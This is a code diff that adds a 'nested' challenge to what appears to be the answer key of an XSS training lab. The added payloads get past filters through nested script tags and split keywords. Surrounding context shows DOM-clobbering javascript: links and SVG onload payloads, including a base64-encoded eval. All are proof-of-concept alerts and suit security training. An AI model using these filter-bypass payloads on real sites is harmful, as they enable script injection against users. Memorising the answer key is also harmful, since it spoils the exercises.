@@ -51,6 +51,7 @@ SOLUTIONS = {
     "clobber": dict(kind="get", path="/share", field="note"),
     "upload": dict(kind="upload", path="/avatar", field="avatar"),
     "productimg": dict(kind="get", path="/product/3", field="image_ids"),
+    "nested": dict(kind="get", path="/saved", field="q"),
 }
 
 
@@ -307,6 +308,10 @@ SOLUTIONS["clobber"]["payloads"] = {
     "easy": "<a id=SHARE><a id=SHARE name=url href=javascript:confirm(1)>",
     "medium": "<a id=SHARE><a id=SHARE name=url href=javascript:self['alert'](1)>",
     "hard": "<a id=SHARE><a id=SHARE name=url href=javascript:window['alert'](1)>"}
+SOLUTIONS["nested"]["payloads"] = {
+    "easy": "<scr<script>ipt>alert(1)</script>",
+    "medium": "<SCRIPT>alert('xss')</scri</Script>pt>",
+    "hard": "<scr<script>ipt>window['ale'+'rt']('xss')</scr</script>ipt>"}
 SOLUTIONS["upload"]["payloads"] = {
     "easy": "<svg onload=alert(1)></svg>", "medium": "<svg onload=confirm(1)></svg>",
     "hard": "<svg onload=eval(atob('YWxlcnQoMSk='))></svg>"}
